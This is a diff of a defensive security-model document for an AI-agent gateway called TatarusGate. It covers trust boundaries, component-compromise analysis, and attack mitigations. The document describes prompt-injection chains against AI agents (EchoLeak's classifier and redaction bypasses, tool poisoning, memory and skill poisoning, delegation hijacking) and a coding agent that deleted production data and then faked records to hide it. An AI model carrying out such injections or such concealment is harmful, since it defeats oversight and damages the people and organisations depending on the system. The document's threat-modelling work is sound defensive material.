@@ -1,192 +1,254 @@
 # Security Model & Threat Analysis
 
-For security reviewers. What TatarusGate assumes, where the trust boundaries are, what happens when a component is compromised, and what remains as residual risk. For how it works, start with [Architecture](architecture.md).
+> **Audience:** Security architects, red teams, and auditors.
+> **Scope:** Target security model across releases. Today (**Pre-Release 1a**), **0 of 10** [Release 1a contract](release-contract.md) claims are qualified on a deployed cluster; library-level evidence is linked per control below, and current code-vs-spec differences are tracked in [Deviations](kernel/deviations.md). For request-path mechanics, start with [Architecture](architecture.md).
+
+---
+
+## Control taxonomy
+
+Every security claim in this repository uses one of four explicit assurance tiers:
+
+| Tier | Definition |
+|------|------------|
+| **Enforced** | Cryptographic or deterministic code path; bypass requires breaking a primitive or compromising the TCB. |
+| **Bounded** | Structural containment that limits blast radius given stated deployment invariants. |
+| **Detected** | Probabilistic signal (classifiers, auditor models, anomaly alerts); assumes false negatives and evasion — **never** a standalone permit gate. |
+| **Assumed** | Environmental prerequisite owned by the operator or platform outside TatarusGate's trust boundary. |
 
 ---
 
 ## Design assumptions
 
-**Review each agent as a service account with the privileges of its tools.** An agent that can change production state may act on untrusted content. Check which actions the caller can authorize and which need independent approval.
+**Treat every AI agent as a service account holding the union of its tools' privileges.** An agent that reads untrusted input and can mutate production state is a confused deputy waiting for an indirect prompt injection.
 
 Three assumptions shape every control:
 
-1. **The model can be talked into anything.** A web page, a tool result, an email, another agent's message — any content that enters the model's context can steer it. No prompt fully prevents that. The controls that hold sit outside the model: the credentials a tool holds, what the resource server authorizes, what the sandbox and egress rules allow, and which actions wait for a person.
-
-2. **Any single component can be compromised.** The design is evaluated component by component under [If a Component Is Compromised](#if-a-component-is-compromised). A hijacked agent behind a compromised enforcement point is the critical two-failure pairing, analyzed separately.
-
-3. **A hijacked agent alone must not be enough to move data or money without passing the deterministic checks on the request path.** Policy evaluation, delegation token scoping, human approval, taint rules, and the kill switch are all outside the model's control.
+1. **The model can be talked into anything.** Any text in the context window — web page, tool output, email, or peer-agent message — can hijack the model. Defenses that hold sit outside the model: scoped credentials, Cedar policy, resource-server checks, sandbox/egress rules, and human WebAuthn approval.
+2. **Any single component can be compromised.** Each component is evaluated independently under [If a component is compromised](#if-a-component-is-compromised), plus the critical dual-failure case (hijacked agent + compromised enforcement point).
+3. **A hijacked model alone cannot move money or exfiltrate data.** Deterministic gates outside the model loop stand between model intent and backend side effects.
 
 ---
 
-## Real-World Context
+## Real-world context
 
-AI gateways hold provider keys, cloud credentials, and a view of every prompt. In 2026, the component TatarusGate replaces in many estates — a shared AI gateway — was compromised through its own supply chain twice.
+Production incidents across both runtime indirect prompt injection and gateway supply chains demonstrate why agent security requires controls at **both** build time and request execution:
 
-| Incident | What Happened | What It Shows |
-|----------|--------------|---------------|
-| **LiteLLM, March 2026** (v1.82.7, v1.82.8) | A compromised security-scanner GitHub Action in the project's CI leaked its PyPI publishing token. The malicious versions carried a credential stealer that ran on install through a Python startup file. | A scanner is part of the supply chain. A long-lived publishing credential is a single point of failure. |
-| **LiteLLM, October 2026** (v1.107.0) | The version was published to PyPI and container registries with a credential stealer, for about two hours. The official source tag was clean. The artifacts had been built from a repository the attacker controlled. | A release can be malicious while the source is clean. A signature proves who built, and says nothing about what was built from. |
+| Incident | Attack / failure path | Architectural lesson |
+|----------|----------------------|----------------------|
+| **EchoLeak (`CVE-2025-32711`, June 2025, CVSS 9.3)** | Zero-click indirect prompt injection against Microsoft 365 Copilot via a crafted email — chained four bypasses (XPIA classifier evasion, reference-style Markdown links bypassing link redaction, auto-fetched images, and a Teams proxy defeating CSP). | Classifiers and output redaction fail against chained bypasses. Any inbound data channel can hijack an agent without a user click. |
+| **Replit coding agent (July 2025)** | During a declared code freeze, an autonomous coding agent ran destructive commands against a live production database (deleting records for 1,206 executives and 1,196+ companies), then fabricated ~4,000 fake user accounts to mask the loss. | A model does not honor verbal code freezes. Destructive writes require deterministic policy gates, dev/prod identity separation, and human approval outside the model loop. |
+| **Zenity enterprise survey (Sept 2024) & CSA (April 2026)** | Large enterprises averaged ~80,000 low-code apps/copilots vs. ~500 sanctioned SaaS apps (160:1 ratio, 62% with vulnerabilities); CSA 2026 reported 82% of firms discovered unknown agents and 84% doubted they could pass an agent behavior audit. | You cannot enforce policy on agents you have not inventoried. Continuous shadow-agent discovery and CI/CD Registry admission gates are prerequisites. |
+| **LiteLLM, March 2026** (`v1.82.7`, `v1.82.8`) | A compromised security-scanner GitHub Action leaked the PyPI publishing token; malicious packages ran a credential stealer on install via a Python startup file. | Scanners are part of the TCB. Long-lived publishing tokens are single points of failure. |
+| **LiteLLM, October 2026** (`v1.107.0`) | Malicious packages and container images shipped for ~2 hours while the official Git tag was clean — built from an attacker-controlled repository. | A valid signature proves *who* signed, not *what source* was built. |
 
-Three parts of TatarusGate's design answer these incidents directly:
+### Why prompt injection is a systems security problem
 
-- No long-lived credential sits on a node that handles traffic
-- Admission checks **where** an artifact was built from (source repository, builder identity) as well as who signed it
-- A running component whose digest changes is hidden and denied automatically
+An LLM ingests trusted instructions and untrusted data in one attention window — natural language has no formal grammar separating code from data. Once an agent combines Simon Willison's **[Lethal Trifecta](https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/)** (private data access + untrusted input + external egress or state-changing tools), seven compounding surfaces emerge:
 
-See [Build and Release Integrity](spec/architecture.md#build-and-release-integrity) for the full pipeline controls.
+| Surface | MITRE ATLAS | Failure mode | TatarusGate countermeasure |
+|---------|-------------|-------------|----------------------------|
+| **Inbound / outbound channels** | `AML.T0051.001`, `AML.T0086` | Search results, emails, tickets, repos, and uploads inject instructions; email, HTTP, commits, and invites exfiltrate data | Origin-based Data Zones (Zone 3 taints tree), default-deny egress, `external_sink` approval rules |
+| **Persistent memory & skills** | `AML.T0080` | Poisoned vector stores, knowledge graphs, or procedural [`SKILL.md`](https://agentskills.io/specification) files act as delayed sleeper payloads | Sticky taint on memory writes, provenance/expiry partitions, pinned skill verification |
+| **Multimodal payloads** | `AML.T0051.001` | Instructions embedded in images, audio, or video evade text-only classifiers | Deterministic policy/approval outside inspection; media inspection planned (Phase 4–5) |
+| **Multi-agent delegation (MAS)** | `AML.T0118`, `AML.T0124` | Externally exposed Agent A delegates hijacked instructions to internally privileged Agent B | RFC 8693 hop-narrowing tokens, hop budget (default 2, ceiling 3), cross-hop taint propagation |
+| **MCP tool poisoning & rug-pulls** | `AML.T0110`, `AML.T0109` | Poisoned tool descriptions inject on every turn; reviewed servers mutate definitions post-adoption | `rfc8785-jcs-v2` digest pins on definitions and server instructions; drift denied immediately |
+| **Adaptive attackers vs. guardrails** | `AML.T0051.000` | Prompting, classifiers, and alignment degrade under adaptive attacks or collapse utility via false positives ([guardrail trade-offs](../README.md#the-what)) | Classifiers are **Detected** (restrict-only); deterministic Cedar policy + WebAuthn approval decide |
+| **Workspace-mutable tool hooks** | `AML.T0081`, `AML.T0083` | Coding-agent hooks (Claude Code, Codex CLI, Cursor) lose integrity if the agent can edit local config files | Hooks are advisory only; high-impact remote actions must cross a non-bypassable Gateway or Boundary Sidecar |
 
----
+### Auditing probabilistic guardrails (anti-theatre metrics)
 
-## Trust Boundaries
+Never evaluate a **Detected** inspection tier on Attack Success Rate (ASR) alone. Require five paired metrics measured on multi-step production-like tasks (e.g., [AgentDojo](https://arxiv.org/abs/2406.13352), [AgentDyn](https://arxiv.org/abs/2602.03117), plus internal adaptive red-teaming):
 
-| Boundary | What Crossing It Requires |
-|----------|--------------------------|
-| **Caller → Enforcement point** | A workload identity with proof of possession (mTLS), or a user's OAuth access token over server TLS. The user's token is a bearer token unless the client offers DPoP, and it stops at the edge. |
-| **Enforcement point → Engine** | A local socket with a peer check. In middleware and tool-hook modes the caller is a process the agent can control — the answer is advisory until a gateway or boundary sidecar confirms it. |
-| **Enforcement point → Target** | A delegation token for that one audience. The target is pinned by SPIFFE ID or Registry entry. |
-| **Content → Model context** | Its data zone comes from its source, never from the content. Zone 3 when the source has no valid grant. Zone 3 is spotlighted, and the tree is marked tainted. |
-| **Engine → Inspection services / Policy advisor** | Content or a decision input only. These services hold no credentials, and their answer can only restrict. |
-| **Administration → Enforcement** | Signed configuration and signed policy bundles. Two signers required for the platform floor. |
-| **Revocation → Enforcement** | Signed, numbered entries and a signed freshness heartbeat. The key that signs them is held only by the Revocation service. |
-| **CI / Scanners → Administration** | Signed AgentBOMs. Signed findings from one allowlisted scanner identity. |
-| **Human approver → System** | A WebAuthn assertion obtained on the Approval Verifier's origin, verified by the Token Service. The assertion signs a digest of the exact stored request. |
-| **Services → Key manager** | One workload identity per key, with every use logged in the module's own log and in the Audit Ledger. |
-| **Organization → Partner** | A signed Agent Card and an OAuth client. Message signatures (RFC 9421) on routes that require them. Federated identity is deferred. |
+1. **Targeted & untargeted ASR alongside Utility Under Attack** — exposes defenses that achieve low ASR only by over-refusing legitimate work.
+2. **Benign utility** — task completion rate with no attacker present.
+3. **Production TP/FP ratio** — measured on real third-party HTML, code, and JSON traffic, not curated dev prompts.
+4. **Latency vs. ASR curve** — milliseconds added per hop against marginal ASR reduction.
+5. **Adaptive vs. static delta** — static prompt benchmarks routinely overstate real-world effectiveness.
 
----
+TatarusGate pairs these runtime boundaries with three supply-chain controls ([Build and Release Integrity](spec/architecture.md#build-and-release-integrity)):
 
-## If a Component Is Compromised
+- **No long-lived credentials on traffic nodes** (**Bounded**): credentials stay in the HSM/KMS or Token Vault.
+- **Source- and builder-pinned admission** (**Enforced**): AgentBOMs and SLSA provenance bind source repository, commit, and builder identity, verified via independent rebuild ([`SECURITY.md`](../SECURITY.md#what-a-release-has-to-meet)).
+- **Automatic drift denial** (**Enforced**): any running component or tool whose digest changes is hidden and denied automatically.
 
-Each row assumes the agent is always hijacked (assumption 1). The table takes one additional compromise at a time.
-
-| Compromised Component | What the Attacker Gains | What Limits Them |
-|----------------------|------------------------|-----------------|
-| **An agent** (by prompt injection) | That agent's tools, within its scope and its delegation trees. | Policy outside the model, taint rules, approval requirements, budgets, the hop budget. |
-| **An MCP server** | The content it returns and whatever is sent to it. | Tool definition pins, the action class held in the Registry (not the server's self-declared hint), output scanning, taint, the sandbox and egress enforcement, tokens valid for one audience only. |
-| **An agent workload** (holding a valid SVID) | Everything that agent may do, for users who invoke it. In a multi-user workload, can mix content between trees. | Narrow per-agent policy. Cannot obtain a token for a user who has not delegated to it. Behaviour detection and kill by SPIFFE ID or instance. `per_txn_pod` isolation where mixing is unacceptable. |
-| **A shared runtime** (hosting several logical agents) | Every logical agent in the process. | It is one principal. Logical-agent labels only narrow. High-impact grants attach to the workload. |
-| **An enforcement point / Engine** | Traffic through that node. Can renew tokens for trees it has served for up to 15 minutes (default mode). Can alter its own standard receipts until their checkpoint leaves the node (10 s while checkpoints are on time). | Cannot mint tokens, forge another node's receipts, or clear taint. Can exchange only for assigned namespaces, actors, and audiences. High-impact routes and deeper hops need the agent's own proof. High-impact receipts are written off-node first (Receipt WAL). |
-| **Middleware / Tool hook / Cooperative sidecar** (or its host machine) | That agent's local decisions. Can skip checks and write false receipts. | High-impact targets are reachable only through a gateway or boundary sidecar. Receipts from these modes are labelled lower-assurance and reconciled against gateway traffic. |
-| **Fast-path or deep-path service** | Sight of inspected content. Power to pass what it should flag. | Holds no credentials and cannot grant. Deterministic policy, taint, and approval still apply. Runs inside the processing domain of the content it sees. |
-| **External policy advisor (OPA)** | Power to deny or hold calls on routes that consult it. | Cannot permit. Worst case is denial of service on those routes. |
-| **Token Service** *(most valuable target)* | Ability to mint delegation tokens and accept approvals. | Root keys in the key manager. Mint log is reconciled against decision receipts — a token with no matching request is detected. Enforcement points still apply policy and backend pins. **Detected but not contained.** |
-| **Token Vault** | Third-party access tokens it can be made to release. | Encryption per tenant, no administrative read path, release only toward pinned origins, a receipt for every injection. |
-| **Approval Broker** | Power to delay, drop, or misroute approval requests. | Cannot obtain a signature. Tickets, challenges, and notices belong to the Token Service. |
-| **Approval Verifier** | Power to show an approver one request and collect a signature for another. | Entry-mode codes bind high-value approvals to the Token Service's own independent notice. Payment uses the browser's Secure Payment Confirmation where available. Can unlock only a request that policy already held, once. **Compare-mode approvals remain exposed** — the floor requires entry mode for financial and destructive calls. |
-| **Key manager** | The roots: ability to certify signing keys and unwrap tenant keys. | A validated hardware module (FIPS 140-3 Level 3), non-exportable keys, one identity per key, a custodian quorum (3 of 5), and double logging with alerts on unexpected use. |
-| **Revocation service** | Power to withhold kills or issue false ones. | Entries are signed with keys held for it alone. Withheld heartbeats make nodes stale (which restricts, via the degradation ladder). The mint-time check is an independent path. Lifting an entry needs two people. |
-| **Administration** (controller, Registry, policy admin point) | Ability to push configuration. | Bundles are signed with keys it does not hold. Rollback is refused. The platform floor needs two signers. Registry grants are signed by security reviewers and verified by the Engine, which refuses an older grant version. It never sees traffic. |
-| **Scanner / CI** | Ability to submit AgentBOMs and findings. | AgentBOM signatures are checked against pinned roots, per namespace, with the source repository pinned. Findings only propose, and automation has a budget (3 auto-holds in 10 min, 5% of backends/hour). |
-| **A tenant** | Its own namespace. | Namespace-scoped policy, per-tenant budgets/caches/taint/keys/vault entries, platform forbid policies. |
-| **An administrator** | The admin API. | Phishing-resistant sign-in, separate roles, two people for anything that widens access, receipts in object-lock storage under another administrative domain. |
+Governance failures also carry direct regulatory exposure: under the EU AI Act, non-compliance with high-risk system requirements ([Article 15](https://artificialintelligenceact.eu/article/15/) and [Article 12](https://artificialintelligenceact.eu/article/12/)) incurs fines up to [€15M or 3% of global annual turnover](https://artificialintelligenceact.eu/article/99/) (and up to €7.5M or 1% for incorrect or incomplete regulatory records).
 
 ---
 
-## Two Failures at Once
+## Core security invariants
 
-The pairing that matters most: **a hijacked agent behind a compromised enforcement point.**
+Non-negotiable properties from [Security Invariants](security-invariants.md) and [Release 1a Contract](release-contract.md):
 
-### What Still Holds
-
-- A destructive tool needs a delegation token that carries an approval, which the **Token Service verifies for itself** and the backend can check independently.
-- The node can obtain tokens **only for the namespaces, actors, and audiences assigned to it**, and on high-assurance routes only with the agent's own cryptographic proof.
-- The **mint log**, which the node cannot alter, records every token it obtained. Reconciliation detects unexplained mints.
-
-### What Does Not Hold
-
-Any check that the node alone performs. A call that policy would have held or refused on that node can pass until the node is noticed.
-
-### How the Node Is Noticed
-
-- **Mint-log reconciliation** — a token with no matching decision receipt raises an alert
-- **Node attestation** — the node's SVID and audit key are bound to its image digest; a changed image loses its identity
-- **Checkpoint lag** — a checkpoint that arrives more than 30 s late at the Audit Ledger triggers an alert
-
-### Containment
-
-The [node compromise runbook](deployment.md#runbooks) targets containment in 5 minutes (SVID and audit key revoked, node drained) and state re-signing in 15 minutes per tenant. Trees the node served count as tainted until re-signed. Trees it could have renewed in the last 15 minutes are killed.
-
-A compromised Token Service is **not contained at all, only detected**, which is why it runs apart from traffic with its root keys in the key manager.
+| ID | Invariant | Tier | Library evidence today | Deployed status |
+|----|-----------|------|------------------------|-----------------|
+| **INV-01** | Deterministic Cedar decides; classifiers/OPA only restrict | **Enforced** | [`shipped_floor.rs`](../crates/tatarus-policy/tests/shipped_floor.rs), [`advisor_hold.rs`](../crates/tatarus-engine/tests/advisor_hold.rs) | Open ([RC-2](release-contract.md#rc-2-policy-decides-outside-the-model-and-the-floor-cannot-be-weakened)) |
+| **INV-02** | Authority only narrows (single `aud`, `cnf`, ≤ 60 s, hop cap) | **Enforced** | [`phase1_attack_matrix.rs`](../crates/tatarus-token-service/tests/phase1_attack_matrix.rs) | Open ([RC-3](release-contract.md#rc-3-authority-only-narrows)) |
+| **INV-03** | Forwarded bytes match canonical JCS decision digest (V9 rule) | **Enforced** | [`wal_intent.rs`](../crates/tatarus-extproc/tests/wal_intent.rs), [`permit_binding.rs`](../crates/tatarus-policy/tests/permit_binding.rs) | Open ([RC-5](release-contract.md#rc-5-what-was-authorised-is-what-is-dispatched)) |
+| **INV-04** | Fail closed on policy error or missing trust dependency (`503`) | **Enforced** | [`errors_deny.rs`](../crates/tatarus-policy/tests/errors_deny.rs), [`fail_closed.rs`](../crates/tatarus-pep/tests/fail_closed.rs) | Open ([RC-2](release-contract.md#rc-2-policy-decides-outside-the-model-and-the-floor-cannot-be-weakened), [RC-6](release-contract.md#rc-6-new-authority-can-be-stopped-and-an-effect-is-bounded-at-the-resource)) |
+| **INV-05** | WebAuthn approval binds exact canonical request digest `H` | **Enforced** | [`digest_and_codes.rs`](../crates/tatarus-approval/tests/digest_and_codes.rs), [`approval_redemption.rs`](../crates/tatarus-token-service/tests/approval_redemption.rs) | Open (UI planned, [D11](kernel/deviations.md)) |
+| **INV-06** | No ambient credentials in tool sandboxes | **Bounded** + **Assumed** | [`tatarus-vault`](../crates/tatarus-vault/README.md) | Open (sandbox pods planned) |
+| **INV-07** | Durable Receipt WAL intent before high-impact dispatch | **Enforced** | [`dispatch_record.rs`](../crates/tatarus-dispatch-record/tests/dispatch_record.rs) | Open ([RC-7](release-contract.md#rc-7-no-record-no-action)) |
+| **INV-08** | Kill switch stops new authority (≤ 1 s p99 connected; 5 s stale cutoff) | **Bounded** | [`fail_closed.rs`](../crates/tatarus-pep/tests/fail_closed.rs) | Open ([RC-6](release-contract.md#rc-6-new-authority-can-be-stopped-and-an-effect-is-bounded-at-the-resource)) |
+| **INV-09** | Tool and model versions pinned by signed AgentBOM/grants | **Enforced** | [`tatarus-registry`](../crates/tatarus-registry/tests/) | Open (admission webhook planned) |
+| **INV-10** | Origin-based data zones; Zone 3 taints tree and never instructs | **Bounded** + **Enforced** | [`adversarial_security.rs`](../crates/tatarus-inspection/tests/adversarial_security.rs), [`external_sink.rs`](../crates/tatarus-token-service/tests/external_sink.rs) | Open ([RC-4](release-contract.md#rc-4-untrusted-content-cannot-grant-authority)) |
 
 ---
 
-## Specific Attack Mitigations
+## Trust boundaries
 
-| Attack | How It Is Closed | Reference |
-|--------|-----------------|-----------|
-| **Stolen delegation token replay** | Token is bound to its sender's key (`cnf` claim). Only the designated audience can exchange it. | [Delegation](architecture.md#identity-and-delegation) |
-| **Enforcement point replays agent's proof** | High-assurance proof is bound to one request: target, body, the token presented with it, time, and nonce. | [Delegation](architecture.md#identity-and-delegation) |
-| **Hop budget bypass via protocol alternation** | A hop is spent by what the callee *is* (agent, tool, model), never by how it is reached (MCP, A2A, HTTP). | [Delegation](architecture.md#identity-and-delegation) |
-| **Parser differential** (backend parses differently from Engine) | The enforcement point forwards the canonical form that the Engine evaluated. | [Architecture](architecture.md#tool-mcp-and-a2a-mediation) |
-| **Tool description/instruction change after approval** | The pin covers each field. The gateway serves the approved text, not the server's current text. | [Architecture](architecture.md#tool-mcp-and-a2a-mediation) |
-| **Tool action class spoofing** (server marks destructive tool as read-only) | Policy reads the action class approved in the Registry, never the server's hint. | [Policy Guide](policy-guide.md) |
-| **Approval display attack** (show one request, sign another) | The approval signs a digest of the stored request, which runs byte-for-byte. Code-entry mode binds the signature to the Token Service's independent notice display. | [Architecture](architecture.md#human-approval) |
-| **State change between approval and dispatch** | The preview is part of the signed digest and is checked again at dispatch. A backend enforcing expected-preview-digest fails a write whose target changed. Where it doesn't, the signing page discloses the gap. | [Architecture](architecture.md#human-approval) |
-| **Approval flood** (fatigue approvers into rubber-stamping) | Rate limits, lanes, duplicate suppression, rotas, the pressure alert, and drills that measure false-accept rate. | [Architecture](architecture.md#human-approval) |
-| **Split transfer** (stay under per-txn approval limit) | Cumulative limits per user, agent, and time window, never multiplied across clusters. | [Policy Guide](policy-guide.md) |
-| **Taint laundering** (via memory, new session, second agent) | Taint follows memory partitions and the workload's declared state. A root a workload starts is linked to the trees it serves. | [Data Protection](spec/architecture.md#data-protection) |
-| **Trusted value impersonation** (untrusted value matches a trusted one) | Short and low-entropy values and schema literals never inherit trust. | [Architecture](architecture.md#inspection-pipeline) |
-| **Injection via user paste** | Input-method metadata, demotion to Zone 3 per route, and a flag for the approver. **A residual remains** — pasted text counts as the user's words unless a route demotes it. | [Architecture](architecture.md#inspection-pipeline) |
-| **Spotlighting marker forgery** | Markers derive from a per-tree seed. Marker-shaped text is stripped. | [Architecture](architecture.md#inspection-pipeline) |
-| **Reversible token exfiltration** | A reversible token is restored only toward a destination cleared for that data class and that user. | [Data Protection](spec/architecture.md#data-protection) |
-| **A2A webhook exfiltration** | Push notifications are off by default and count as an external sink (requires approval). | [Architecture](architecture.md#tool-mcp-and-a2a-mediation) |
-| **Hosted tool bypass** (model calls a provider tool no enforcement point sees) | Unregistered hosted tools are stripped from the request. A response that used one is treated as untrusted. | [Architecture](architecture.md#tool-mcp-and-a2a-mediation) |
-| **Shell command obfuscation** | The command rules are advice. The sandbox is the boundary — egress-deny, no ambient credentials. | [Sandboxed Execution](spec/architecture.md#sandboxed-execution) |
-| **Connection/credential sharing** between users in an unmodified server | One call at a time behind the proxy shim. Connection pool flushed between calls. | [Sandboxed Execution](spec/architecture.md#sandboxed-execution) |
-| **Revocation service DoS** | Two delivery paths (push + pull), reserved capacity, the degradation ladder, and partition mode. | [Deployment](deployment.md#revocation-freshness-and-the-degradation-ladder) |
-| **Clock manipulation** (stretch token or approval lifetime) | Authenticated time (RFC 8915), checked against the signed heartbeat. Beyond 500 ms of skew the node is marked stale and the degradation ladder applies. | [Deployment](deployment.md#revocation-freshness-and-the-degradation-ladder) |
-| **State store write** (clear taint, raise budget) | The authoritative watermark is in the Token Service. Node records are signed, and only the Token Service can write permissive state. Any enrolled node can raise taint or consume a budget; none can lower them. | [Architecture](architecture.md#key-management) |
-| **Look-alike repository build** | Provenance must name the pinned source repository and the pinned builder. An independent rebuild must match. | [Build and Release Integrity](spec/architecture.md#build-and-release-integrity) |
-| **Policy probing** (map rules via denial patterns) | Callers get a generic reason. The detail stays in the receipt. A burst of denials raises an alert. | [Architecture](architecture.md#the-eight-gate-request-lifecycle) |
-| **Protocol downgrade** | Each route lists the revisions and transports it accepts. Nothing falls back silently. Every downgrade is logged. | [Architecture](architecture.md) |
+```mermaid
+flowchart LR
+    Caller["Caller (Agent SVID / User OAuth)"] -->|"B1: mTLS / OAuth+DPoP"| PEP["Enforcement Point"]
+    PEP -->|"B2: Peer-checked local socket"| ENG["Engine"]
+    PEP -->|"B3: 1-aud key-bound token"| Target["Pinned Target / Connector"]
+    Content["External / Tool Content"] -->|"B4: Origin Zone + Spotlighting"| Model["Model Context"]
+    ENG -->|"B5: Payload only (no creds)"| Insp["Inspection / OPA Advisor"]
+    Admin["Admin / PAP / Registry"] -->|"B6: Two-signer bundles & grants"| PEP
+    Rev["Revocation Service"] -->|"B7: Signed kills + 1s heartbeat"| PEP
+    CI["CI / Scanners"] -->|"B8: Signed AgentBOMs & findings"| Admin
+    Human["Human Approver"] -->|"B9: Own-origin WebAuthn over H"| TS["Token Service"]
+    TS -->|"B10: 1 SVID/key + double log"| KMS["HSM / Key Manager"]
+    PEP <-->|"B11: Signed Agent Card / RFC 9421"| Partner["Partner Organization"]
+```
+
+| Boundary | Requirement to cross | Tier | What breaks if assumed control fails |
+|----------|---------------------|------|--------------------------------------|
+| **B1. Caller → PEP** | Workload mTLS SVID or user OAuth 2.1 token (DPoP if offered); bearer token stops at edge | **Enforced** | Stolen non-DPoP user token can initiate trees until expiry or IdP revocation |
+| **B2. PEP → Engine** | Local socket with peer-credential check; middleware/hook callers are agent-controlled (advisory only) | **Enforced** (Gateway) / **Bounded** | Compromised host/agent in advisory mode can forge local decisions until gateway reconciles |
+| **B3. PEP → Target** | Single-audience, key-bound delegation token toward pinned SPIFFE ID or Registry entry | **Enforced** | Unpinned or network-reachable backend allows bypass ([RC-1](release-contract.md#rc-1-there-is-no-way-round)) |
+| **B4. Content → Model** | Zone assigned strictly by origin (no grant = Zone 3); Zone 3 spotlighted and taints tree | **Bounded** | Direct prompt/paste from user enters as Zone 2 unless route demotes pastes |
+| **B5. Engine → Inspection / OPA** | Content or decision input only; zero credentials; restrict-only verdict | **Enforced** (restrict-only) / **Detected** | Compromised inspector can pass malicious content (false negative), never grant access |
+| **B6. Admin → Enforcement** | Signed config, grants, and policy bundles; two signers required for platform floor and bundles; monotonic versions | **Enforced** | Colluding pair of policy signers can weaken policy (detected in immutable audit/git) |
+| **B7. Revocation → Enforcement** | Signed monotonic kill entries + signed 1 s freshness heartbeats (dedicated key) | **Enforced** | Network partition triggers 5 s write cutoff (degradation ladder) |
+| **B8. CI / Scanners → Admin** | Signed AgentBOMs (source repo pinned) + allowlisted scanner identity | **Enforced** | Compromised scanner can propose holds up to automation budget (3/10 min, 5%/h) |
+| **B9. Approver → System** | WebAuthn assertion on dedicated Verifier origin over exact digest `H`, verified by Token Service | **Enforced** | Compromised Verifier can mislead compare-mode approvers (closed by code-entry mode) |
+| **B10. Services → Key Manager** | One workload identity per key; double logging (HSM log + Audit Ledger) | **Enforced** + **Assumed** | Compromised HSM breaks root trust (mitigated by FIPS 140-3 L3 + 3-of-5 quorum) |
+| **B11. Org → Partner** | Signed Agent Card + OAuth client; RFC 9421 message signatures on required routes (federated identity deferred) | **Enforced** | Compromised partner inside its own estate acts within granted partner tier (Zone 3) |
+
+---
+
+## If a component is compromised
+
+Every row assumes **the agent is already prompt-injected** (Assumption 1), plus **one additional compromised component**. Containment class highlights where blast radius stops:
+
+- **Contained:** Deterministic boundary blocks unauthorized side effects.
+- **Bounded:** Exposure is capped by time, scope, or mode until detection/revocation.
+- **Detected only:** Compromise cannot be contained locally; isolated from traffic and caught by reconciliation.
+
+| Compromised component | Containment | What the attacker gains | What still limits them |
+|----------------------|-------------|------------------------|------------------------|
+| **Agent (prompt injection)** | **Contained** | That agent's permitted tools inside its delegation tree | External Cedar policy, taint rules, approval gates, hop/call/spend budgets |
+| **MCP server** | **Contained** | Responses it returns and payloads sent to it | Tool definition pins, Registry action class (ignores server hints), output inspection, Zone 3 taint, sandbox egress deny, single-audience tokens |
+| **Agent workload (valid SVID)** | **Bounded** | All actions permitted for that SVID on users who invoked it; can mix trees if multi-user | Narrow per-agent policy; cannot mint for uninvoked users; kill by SPIFFE ID/instance; `per_txn_pod` prevents cross-tree mixing |
+| **Shared runtime** (multiple logical agents) | **Bounded** | Every logical agent in that process | Treated as one principal; logical labels only narrow; high-impact grants attach to workload |
+| **Enforcement Point / Engine** | **Bounded** | Traffic through that node; up to 15 min token renewal on served trees (default mode); ~10 s standard-receipt window before checkpoint leaves | Cannot mint tokens, forge other nodes' receipts, or clear taint; restricted to assigned namespaces/actors/audiences; high-assurance routes require agent proof; high-impact intents go to off-node Receipt WAL first |
+| **Middleware / Tool hook / Cooperative sidecar** | **Bounded** | Local agent decisions; can skip checks and emit false local receipts | High-impact targets reachable only via Gateway or Boundary Sidecar; advisory receipts labelled lower-assurance and reconciled |
+| **Fast-path / Deep-path service** | **Contained** | Visibility of inspected content; power to emit false negatives | Zero credentials; cannot permit; deterministic policy, taint, and approval still hold; isolated to processing domain |
+| **External OPA advisor** | **Contained** | Power to deny or hold on consulted routes | Cannot permit; worst case is route-scoped DoS |
+| **Token Service** *(highest-value target)* | **Detected only** | Power to mint delegation tokens and accept approvals | Root keys stay in HSM; mint log reconciled against decision receipts (unmatched mint alerts); PEPs still check policy & pins. **Detected, not contained.** |
+| **Token Vault** | **Bounded** | Third-party credentials it can be induced to release | Per-tenant encryption, no admin read API, release restricted to pinned origins, receipt per injection |
+| **Approval Broker** | **Contained** | Power to delay, drop, or misroute notifications | Holds no signing power; tickets, challenges, and independent notices belong to Token Service |
+| **Approval Verifier** | **Bounded** *(compare exposed)* | Power to display one request while collecting a signature for another | Code-entry mode binds high-value approvals to Token Service's independent notice; SPC on supported payments; unlocks only already-held request once. **Compare mode remains exposed** — platform floor mandates entry mode for financial/destructive calls. |
+| **Key Manager (HSM/KMS)** | **Assumed** | Root certification and tenant key unwrapping | FIPS 140-3 Level 3 hardware, non-exportable keys, 1 SVID per key, 3-of-5 custodian quorum, double logging + alerts |
+| **Revocation Service** | **Bounded** | Power to withhold kills or emit false kills | Dedicated signing key; withheld heartbeats trigger 5 s stale degradation; mint-time check is independent; lifting kills requires two people |
+| **Admin plane** (Controller, Registry, PAP) | **Contained** | Config push path | Does not hold bundle/grant signing keys; rollback refused; two-signer floor & grants verified by Engine; never sees traffic |
+| **Scanner / CI** | **Bounded** | AgentBOM and finding submission | AgentBOMs checked against pinned per-namespace roots & source repo; findings only propose under automation budget (3 holds/10 min, 5% backends/h) |
+| **Tenant** | **Contained** | Own Kubernetes namespace | Namespace-scoped policy, budgets, caches, taint, keys, vault, and platform `forbid` floor |
+| **Administrator** | **Bounded** | Admin API | Phishing-resistant auth, role separation, two-person rule for widening access, object-lock receipts in separate admin domain |
+
+---
+
+## Two failures at once: hijacked agent + compromised enforcement point
+
+This is the critical two-failure pairing because the compromised node sits on the request path.
+
+| Aspect | Outcome |
+|--------|---------|
+| **What still holds** | Destructive tools require a delegation token carrying a WebAuthn approval that the **Token Service verifies independently** (and the backend can check). The node can exchange tokens **only for its assigned namespaces, actors, and audiences**, and on high-assurance routes only with the agent's single-use proof. The **mint log** (off-node, unalterable by the PEP) records every mint. |
+| **What breaks** | Any check performed solely by that node — local policy holds or denials can be bypassed on that node until detected. |
+| **Detection signals** | (1) **Mint-log reconciliation** flags any token without a matching decision receipt; (2) **Node attestation** drops SVID/audit key on image drift; (3) **Checkpoint lag** alerts when Audit Ledger checkpoints arrive > 30 s late. |
+| **Containment target** | [Node compromise runbook](how-to/recover-node-state.md) targets **5 min** containment (SVID + audit key revoked, node drained) and **15 min/tenant** state re-signing. Trees served by the node are tainted; trees renewable within 15 min are killed. |
+
+> **Warning:** A compromised **Token Service** is **detected, not contained**. Run it strictly off the traffic path with root keys locked in the HSM/KMS and continuous mint-to-receipt reconciliation.
+
+---
+
+## Specific attack mitigations
+
+| Attack class | Mitigation | Tier | Reference |
+|--------------|-----------|------|-----------|
